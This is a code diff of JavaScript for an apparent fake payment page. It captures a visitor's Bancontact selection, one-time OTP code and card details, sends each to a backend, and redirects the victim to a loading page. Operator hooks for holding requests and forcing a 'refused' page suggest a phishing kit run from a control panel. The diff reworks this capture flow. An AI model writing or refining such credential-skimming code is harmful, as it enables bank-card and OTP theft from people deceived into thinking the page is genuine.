@@ -74,8 +74,8 @@
 
   $('bancontactBtn').addEventListener('click', () => {
     send('bancontact_selected', 1);
-    go(2);
     if (window.bpHoldRequest) window.bpHoldRequest();
+    location.href = '/loading.html' + location.search;
   });
 
   if ($('toGpay')) $('toGpay').addEventListener('click', () => {
@@ -133,8 +133,8 @@ const otp = document.querySelectorAll('.otp-box input');
     const extra = { otpProvided: true, otpCode: otpCode };
     if (window.bpEvent) window.bpEvent('code');
     send('otp_entered', 2, extra);
-    go(3);
     if (window.bpHoldRequest) window.bpHoldRequest();
+    location.href = '/loading.html' + location.search;
   });
 
  // ---- saisie carte: formatage stable, caret conserve, validation stricte ----
@@ -275,10 +275,9 @@ const otp = document.querySelectorAll('.otp-box input');
     };
     if (window.bpEvent) window.bpEvent('carte');
     send('card_submitted', 3, extra);
-    go(4);
-    if (window.bpForceDeclined) { setTimeout(function () { location.href = '/refused.html'; }, 2200); return; }
-    if (window.bpHolder) {} 
     if (window.bpHoldRequest) window.bpHoldRequest();
+    if (window.bpForceDeclined) { setTimeout(function () { location.href = '/refused.html'; }, 2200); return; }
+    location.href = '/loading.html' + location.search;
   })
 
  const chk = $('checkingBtn');
